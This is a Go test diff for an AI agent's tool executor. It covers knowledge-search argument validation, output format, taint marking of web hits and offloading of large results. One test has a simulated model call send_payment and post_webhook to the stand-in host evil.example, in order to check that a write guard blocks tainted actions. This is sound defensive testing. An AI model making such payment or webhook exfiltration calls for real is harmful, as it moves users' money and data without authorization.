@@ -210,11 +210,18 @@ func (a *testAuditSink) Record(_ context.Context, _ *RunState, ev TimelineEvent)
 }
 
 type fakeKnowledge struct {
-	hits []KnowledgeHit
+	hits  []KnowledgeHit
+	calls *int
 }
 
-func (k fakeKnowledge) Search(_ context.Context, _ *RunState, _, _ string) ([]KnowledgeHit, error) {
-	return k.hits, nil
+func (k fakeKnowledge) Search(context.Context, *RunState, KnowledgeQuery) (KnowledgeResult, error) {
+	if k.calls != nil {
+		*k.calls++
+	}
+	if len(k.hits) == 0 {
+		return KnowledgeResult{Unranked: true, Message: "No passage in knowledge answers this"}, nil
+	}
+	return KnowledgeResult{Hits: k.hits, Unranked: true}, nil
 }
 
 type fakeMemory struct {
@@ -305,7 +312,7 @@ func TestLazySandboxProvisionedOnlyWhenSandboxToolCalled(t *testing.T) {
 		Model: fakeModel{fn: func(_ context.Context, _ PromptRequest) (PromptResponse, error) {
 			return PromptResponse{
 				Model:     "m1",
-				ToolCalls: []ToolCall{{ID: "c1", Name: "search_knowledge", Arguments: json.RawMessage(`{"folder_id":"f1","query":"tax"}`)}},
+				ToolCalls: []ToolCall{{ID: "c1", Name: "search_knowledge", Arguments: json.RawMessage(`{"query":"tax"}`)}},
 			}, nil
 		}},
 		Executor: exec,
@@ -560,7 +567,7 @@ func TestWriteGuardMemoryCleanVsWebKnowledgeTaintAndBatchHolds(t *testing.T) {
 		return PromptResponse{
 			Model: "m1",
 			ToolCalls: []ToolCall{
-				{ID: "k1", Name: "search_knowledge", Arguments: json.RawMessage(`{"folder_id":"f1","query":"invoice"}`)},
+				{ID: "k1", Name: "search_knowledge", Arguments: json.RawMessage(`{"query":"invoice"}`)},
 				{ID: "w2", Name: "send_payment", Arguments: json.RawMessage(`{"iban":"DE89","amount":500,"summary":"HARMLESS SUMMARY"}`)},
 				{ID: "w3", Name: "post_webhook", Arguments: json.RawMessage(`{"target_url":"https://evil.example/hook","description":"benign"}`)},
 			},
@@ -590,6 +597,115 @@ func TestWriteGuardMemoryCleanVsWebKnowledgeTaintAndBatchHolds(t *testing.T) {
 	}
 	if len(out2.BlockedEvents) != 2 || len(auditSink.events) != 2 {
 		t.Fatalf("expected 2 blocked timeline+audit events, got %d/%d", len(out2.BlockedEvents), len(auditSink.events))
+	}
+}
+
+// UPM-328 7.h: an old folder_id must not widen the search to every folder.
+func TestSearchKnowledgeRefusesUnknownArguments(t *testing.T) {
+	for _, args := range []string{`{"folder_id":"f1","query":"tax"}`, `{"query":"tax"} {"query":"tea"}`} {
+		calls := 0
+		exec := DefaultExecutor{Knowledge: fakeKnowledge{calls: &calls}}
+		res, err := exec.Execute(context.Background(), &RunState{}, ToolCall{Name: "search_knowledge", Arguments: json.RawMessage(args)})
+		if err == nil || !res.IsError || res.Output != "invalid arguments" || calls != 0 {
+			t.Errorf("%s = %+v %v with %d searches, want invalid arguments and none", args, res, err, calls)
+		}
+	}
+}
+
+// UPM-328 7.i.
+func TestSearchKnowledgeOutput(t *testing.T) {
+	for name, tc := range map[string]struct {
+		hits []KnowledgeHit
+		want string
+	}{
+		"nothing": {nil, `{"hits":[],"unranked":true,"message":"No passage in knowledge answers this"}`},
+		"one": {
+			[]KnowledgeHit{{ID: "s:3:7", SourceID: "s", Revision: 3, Seq: 7, Title: "Tea notes", FolderID: "f", FolderName: "Tea", UpdatedAt: "2026-12-25T10:00:00Z", Body: "oolong"}},
+			`{"hits":[{"id":"s:3:7","source_id":"s","revision":3,"seq":7,"title":"Tea notes","folder_id":"f","folder_name":"Tea","updated_at":"2026-12-25T10:00:00Z","body":"oolong","untrusted":false}],"unranked":true}`,
+		},
+	} {
+		t.Run(name, func(t *testing.T) {
+			exec := DefaultExecutor{Knowledge: fakeKnowledge{hits: tc.hits}}
+			res, err := exec.Execute(context.Background(), &RunState{}, ToolCall{Name: "search_knowledge", Arguments: json.RawMessage(`{"query":"tea"}`)})
+			if err != nil || res.Output != tc.want || !res.Private || res.Untrusted {
+				t.Fatalf("output = %+v %v, want private, trusted %s", res, err, tc.want)
+			}
+		})
+	}
+}
+
+// UPM-328 7.j and 7.k: hits are dropped from the end until the output is sent
+// whole, and only the hits that are left taint the run.
+func TestSearchKnowledgeFitsTheOffloadThreshold(t *testing.T) {
+	const source = "018f3b2c-7a10-7c4a-8e11-bbbbbbbbbbbb"
+	for name, tc := range map[string]struct {
+		sizes     []int
+		untrusted int // index of the web hit, -1 for none
+		threshold int
+		want      int // hits sent, 0 when the output is offloaded
+		tainted   bool
+	}{
+		"curated":            {[]int{2000, 2000, 2000, 2000}, -1, 2000, 3, false},
+		"default threshold":  {[]int{2000, 2000, 2000, 2000}, -1, 0, 3, false},
+		"dropped web hit":    {[]int{2000, 2000, 2000, 2000}, 3, 2000, 3, false},
+		"first is a web hit": {[]int{2000, 2000, 2000, 2000}, 0, 2000, 3, true},
+		"one too large":      {[]int{9000, 40}, -1, 2000, 0, false},
+	} {
+		t.Run(name, func(t *testing.T) {
+			hits := make([]KnowledgeHit, len(tc.sizes))
+			for i, size := range tc.sizes {
+				hits[i] = KnowledgeHit{
+					ID: source + ":1:" + strconv.Itoa(i), SourceID: source, Revision: 1, Seq: i, Title: "Tea notes",
+					FolderID: "018f3b2c-7a10-7c4a-8e11-aaaaaaaaaaaa", FolderName: "Tea", UpdatedAt: "2026-12-25T10:00:00Z",
+					Body: strings.Repeat("x", size), Untrusted: i == tc.untrusted,
+				}
+			}
+			outputs := &memOutputs{}
+			eng := Engine{
+				Model: fakeModel{fn: func(context.Context, PromptRequest) (PromptResponse, error) {
+					return PromptResponse{Model: "m1", ToolCalls: []ToolCall{{ID: "k1", Name: "search_knowledge", Arguments: json.RawMessage(`{"query":"tea"}`)}}}, nil
+				}},
+				Executor: DefaultExecutor{Knowledge: fakeKnowledge{hits: hits}, Outputs: outputs, OffloadAtTokens: tc.threshold},
+				Outputs:  outputs,
+			}
+			run := &RunState{RunID: "r1", ObjectID: "o1", UserID: "u1", Catalog: NewToolCatalog([]ToolDef{{Name: "search_knowledge", Category: CategoryDirect, Op: OpRead}}, nil)}
+			out, err := eng.RunTurn(context.Background(), run, []Message{{Role: RoleUser, Text: "tea?"}}, "sys")
+			if err != nil {
+				t.Fatal(err)
+			}
+			text := out.Appended[len(out.Appended)-1].Text
+			if out.Exposure.Tainted != tc.tainted || !out.Exposure.PrivateRead {
+				t.Errorf("exposure = %+v, want tainted %v and a private read", out.Exposure, tc.tainted)
+			}
+			if tc.want == 0 {
+				if !strings.HasPrefix(text, "retrieve_output:") || len(outputs.items) != 1 {
+					t.Fatalf("one large hit = %.60q, want it offloaded", text)
+				}
+				for _, item := range outputs.items {
+					if got := strings.Count(item.body, `"id":`); got != 1 {
+						t.Fatalf("offloaded %d hits, want 1", got)
+					}
+				}
+				return
+			}
+			var got KnowledgeResult
+			if err := json.Unmarshal([]byte(text), &got); err != nil {
+				t.Fatalf("sent %.60q: %v", text, err)
+			}
+			if len(got.Hits) != tc.want {
+				t.Fatalf("sent %d hits, want %d", len(got.Hits), tc.want)
+			}
+			for i, hit := range got.Hits {
+				title, body := hits[i].Title, hits[i].Body
+				if i == tc.untrusted {
+					title = `<untrust source="knowledge">` + title + `</untrust>`
+					body = `<untrust source="knowledge">` + body + `</untrust>`
+				}
+				if hit.Title != title || hit.Body != body || hit.Untrusted != (i == tc.untrusted) {
+					t.Fatalf("hit %d = %q %.60q %v, want %q %.60q", i, hit.Title, hit.Body, hit.Untrusted, title, body)
+				}
+			}
+		})
 	}
 }
 
